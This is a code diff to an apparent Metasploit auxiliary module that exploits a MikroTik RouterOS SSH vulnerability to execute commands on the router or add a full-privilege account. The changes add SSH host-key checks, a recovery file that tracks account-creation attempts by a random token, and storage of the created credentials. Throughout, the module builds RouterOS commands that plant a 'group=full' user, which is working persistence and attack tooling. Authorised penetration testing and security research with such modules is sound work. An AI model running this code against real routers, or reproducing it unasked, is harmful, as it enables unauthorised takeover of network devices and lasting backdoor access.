@@ -6,6 +6,8 @@
 ##
 
 require 'msf/core/exploit/remote/ssh/mikrotrick'
+require 'msf/core/exploit/remote/ssh/mikrotrick/account_recovery'
+require 'metasploit/framework/data_service/remote/http/error'
 
 class MetasploitModule < Msf::Auxiliary
   include Msf::Exploit::Remote::SSH
@@ -29,7 +31,7 @@ class MetasploitModule < Msf::Auxiliary
         'Author' => [
           'CERT Polska', # Vulnerability discovery and disclosure
           'DigiProSec', # Public exploit and protocol research
-          'tmoose' # Metasploit module
+          'bwatters-r7' # Metasploit module
         ],
         'License' => MSF_LICENSE,
         'References' => [
@@ -58,6 +60,10 @@ class MetasploitModule < Msf::Auxiliary
       OptString.new('CMD', [true, 'Native, single-line RouterOS command or script', '/system resource print without-paging'], conditions: %w[ACTION == Execute]),
       OptString.new('NEW_USERNAME', [false, 'Account to create; a realistic username is generated when unset'], conditions: %w[ACTION == AddUser]),
       OptString.new('NEW_PASSWORD', [false, 'Password for the new account; a random password is generated when unset'], conditions: %w[ACTION == AddUser])
+    ])
+    register_advanced_options([
+      OptPath.new('SSHKnownHostsFile', [false, 'OpenSSH known_hosts file used to require a trusted SSH host key; unset uses Framework defaults']),
+      OptBool.new('ResolvePendingAccount', [false, 'Mark the saved AddUser attempt resolved after manual reconciliation; does not alter the router or create an account', false], conditions: %w[ACTION == AddUser])
     ])
   end
 
@@ -88,6 +94,8 @@ class MetasploitModule < Msf::Auxiliary
 
   def run
     fail_with(Failure::BadConfig, 'SSH_TIMEOUT must be greater than zero') unless datastore['SSH_TIMEOUT'].to_i.positive?
+    return add_user if action.name == 'AddUser' && datastore['ResolvePendingAccount']
+
     establish_console unless @console && @console_target == console_target
     case action.name
     when 'Execute'
@@ -100,6 +108,8 @@ class MetasploitModule < Msf::Auxiliary
     fail_with(Failure::NotVulnerable, "The RouterOS SSH exploit was rejected: #{e.message}")
   rescue Msf::Exploit::Remote::SSH::Mikrotrick::UnexpectedReply => e
     fail_with(Failure::UnexpectedReply, "The RouterOS console returned unexpected output: #{e.message}")
+  rescue Net::SSH::HostKeyUnknown, Net::SSH::HostKeyMismatch => e
+    fail_with(Failure::BadConfig, "SSH host-key verification failed: #{e.message}; verify SSHKnownHostsFile against a trusted copy of the router's key")
   rescue Timeout::Error => e
     elog('MikroTrick operation timed out', error: e)
     fail_with(Failure::TimeoutExpired, 'The RouterOS SSH operation timed out; increase SSH_TIMEOUT if needed')
@@ -132,12 +142,15 @@ class MetasploitModule < Msf::Auxiliary
 
   def ssh_options
     options = ssh_client_defaults.merge(port: rport)
+    if datastore['SSHKnownHostsFile'].present?
+      options.merge!(verify_host_key: :always, user_known_hosts_file: [datastore['SSHKnownHostsFile']], global_known_hosts_file: [])
+    end
     options[:verbose] = :debug if datastore['SSH_DEBUG']
     options
   end
 
   def console_target
-    [rhost, rport, datastore['SSH_TIMEOUT']]
+    [rhost, rport, datastore['SSH_TIMEOUT'], datastore['SSHKnownHostsFile']]
   end
 
   def ros_quote(value)
@@ -145,24 +158,131 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def add_user
-    username = datastore['NEW_USERNAME'].presence || Faker::Internet.username(specifier: 8..16)
-    password = datastore['NEW_PASSWORD'].presence || Rex::Text.rand_text_alphanumeric(24)
+    account_recovery.synchronize do |recovery|
+      records = recovery.read
+      account = records.find { |record| record['status'] == 'pending' }
+
+      if datastore['ResolvePendingAccount']
+        fail_with(Failure::BadConfig, 'There is no pending account attempt to resolve') unless account
+
+        account_status(account, 'resolved', recovery, records)
+        print_status("Marked account attempt #{account['username'].inspect} resolved; recovery details remain in #{recovery.path}")
+        next
+      end
+
+      if account
+        print_account_recovery(account, recovery.path)
+        case pending_account_state(account)
+        when 'owned'
+          account_status(account, 'created', recovery, records)
+          report_created_account(account, recovery.path, recovered: true)
+          next
+        when 'absent'
+          print_status("Retrying the saved account attempt for #{account['username'].inspect}")
+        else
+          fail_with(Failure::BadConfig, 'The pending account name belongs to an account without the saved ownership marker; reconcile it manually, then run with ResolvePendingAccount true')
+        end
+      else
+        account = {
+          'host' => rhost, 'port' => rport,
+          'username' => datastore['NEW_USERNAME'].presence || Faker::Internet.username(specifier: 8..16),
+          'password' => datastore['NEW_PASSWORD'].presence || Rex::Text.rand_text_alphanumeric(24),
+          'token' => Rex::Text.rand_text_hex(32), 'status' => 'pending'
+        }
+        records << account
+        recovery.write(records)
+        print_account_recovery(account, recovery.path)
+      end
+
+      create_account(account, recovery, records)
+    end
+  rescue Msf::Exploit::Remote::SSH::Mikrotrick::AccountRecovery::Error => e
+    elog('MikroTrick account recovery failed', error: e)
+    fail_with(Failure::BadConfig, "Could not manage the account recovery record: #{e.message}")
+  end
+
+  def account_recovery
+    Msf::Exploit::Remote::SSH::Mikrotrick::AccountRecovery.new(
+      directory: File.join(Msf::Config.local_directory, 'mikrotrick'), host: rhost, port: rport
+    )
+  end
+
+  def account_status(account, status, recovery, records)
+    previous = account['status']
+    account['status'] = status
+    recovery.write(records)
+  rescue Msf::Exploit::Remote::SSH::Mikrotrick::AccountRecovery::Error
+    account['status'] = previous
+    raise
+  end
+
+  def account_selector(account)
+    "name=#{ros_quote(account['username'])} and comment=#{ros_quote(account['token'])}"
+  end
+
+  def print_account_recovery(account, path)
+    print_status("Account #{account['username'].inspect} recovery details: #{path}")
+    print_status("Remove it when finished with: /user remove [find where #{account_selector(account)}]")
+  end
+
+  def pending_account_state(account)
+    marker = Rex::Text.rand_text_alpha(18)
+    states = %w[absent owned conflict].to_h { |state| [state, "#{marker}#{state}"] }
+    command = ":if ([:len [/user find where name=#{ros_quote(account['username'])}]] = 0) do={:put #{ros_quote(states['absent'])}} else={:if ([:len [/user find where #{account_selector(account)} and group=full]] = 1) do={:put #{ros_quote(states['owned'])}} else={:put #{ros_quote(states['conflict'])}}}"
+    output = @console.execute(command).lines.map(&:strip)
+    state = states.find { |_name, value| output.include?(value) }&.first
+    raise Msf::Exploit::Remote::SSH::Mikrotrick::UnexpectedReply, 'RouterOS did not confirm the pending account state' unless state
+
+    state
+  end
+
+  def create_account(account, recovery, records)
+    username = account['username']
+    password = account['password']
     marker = Rex::Text.rand_text_alpha(18)
     created = "#{marker}created"
     exists = "#{marker}exists"
-    command = ":if ([:len [/user find where name=#{ros_quote(username)}]] != 0) do={:put #{ros_quote(exists)}} else={/user add name=#{ros_quote(username)} group=full password=#{ros_quote(password)}; :put #{ros_quote(created)}}"
+    # The random comment lets a later run distinguish this account from an
+    # unrelated account that happens to have the same name after a lost reply.
+    command = ":if ([:len [/user find where name=#{ros_quote(username)}]] != 0) do={:put #{ros_quote(exists)}} else={/user add name=#{ros_quote(username)} group=full password=#{ros_quote(password)} comment=#{ros_quote(account['token'])}; :put #{ros_quote(created)}}"
     output = @console.execute(command).lines.map(&:strip)
-    fail_with(Failure::BadConfig, "The RouterOS account #{username.inspect} already exists; select another NEW_USERNAME") if output.include?(exists)
-    fail_with(Failure::UnexpectedReply, 'RouterOS did not confirm account creation') unless output.include?(created)
+    if output.include?(exists)
+      account_status(account, 'exists', recovery, records)
+      fail_with(Failure::BadConfig, "The RouterOS account #{username.inspect} already exists; select another NEW_USERNAME")
+    end
+    raise Msf::Exploit::Remote::SSH::Mikrotrick::UnexpectedReply, 'RouterOS did not confirm account creation' unless output.include?(created)
 
-    store_valid_credential(
-      user: username,
-      private: password,
-      proof: "Created RouterOS full-group account through MikroTrick on #{@routeros_version}",
-      service_data: { address: rhost, port: rport, service_name: 'ssh', protocol: 'tcp', origin_type: :service }
+    account_status(account, 'created', recovery, records)
+    report_created_account(account, recovery.path)
+  ensure
+    if account['status'] == 'pending'
+      print_warning("Account creation is unconfirmed; the next AddUser run will reconcile #{username.inspect} using #{recovery.path}")
+    end
+  end
+
+  def report_created_account(account, recovery_path, recovered: false)
+    print_good("#{recovered ? 'Recovered' : 'Created'} full-privilege RouterOS account #{account['username'].inspect} with password #{account['password'].inspect}")
+    print_status("Remove it when finished with: /user remove [find where #{account_selector(account)}]")
+    unless active_db?
+      print_warning("The credential database is inactive; account details are saved in #{recovery_path}")
+      return
+    end
+
+    login = create_credential_and_login(
+      address: rhost, port: rport, service_name: 'ssh', protocol: 'tcp',
+      workspace_id: myworkspace_id, origin_type: :service, module_fullname: fullname,
+      username: account['username'], private_data: account['password'], private_type: :password,
+      status: Metasploit::Model::Login::Status::UNTRIED,
+      proof: "Created RouterOS full-group account through MikroTrick on #{@routeros_version}; ordinary SSH login has not been tested"
     )
-    print_good("Created full-privilege RouterOS account #{username.inspect} with password #{password.inspect}")
-    print_status("Remove it when finished with: /user remove [find where name=#{ros_quote(username)}]")
+    if login
+      print_status('Recorded the account credentials with an untried SSH login')
+    else
+      print_warning("The credential database did not confirm recording the account; recovery details: #{recovery_path}")
+    end
+  rescue ActiveRecord::ActiveRecordError, Metasploit::Framework::DataService::Remote::HttpError, Rex::ConnectionError, IOError, SystemCallError, RuntimeError => e
+    elog('Recording MikroTrick account credentials failed', error: e)
+    print_warning("Could not record the account in the credential database; recovery details: #{recovery_path}")
   end
 
   def close_console
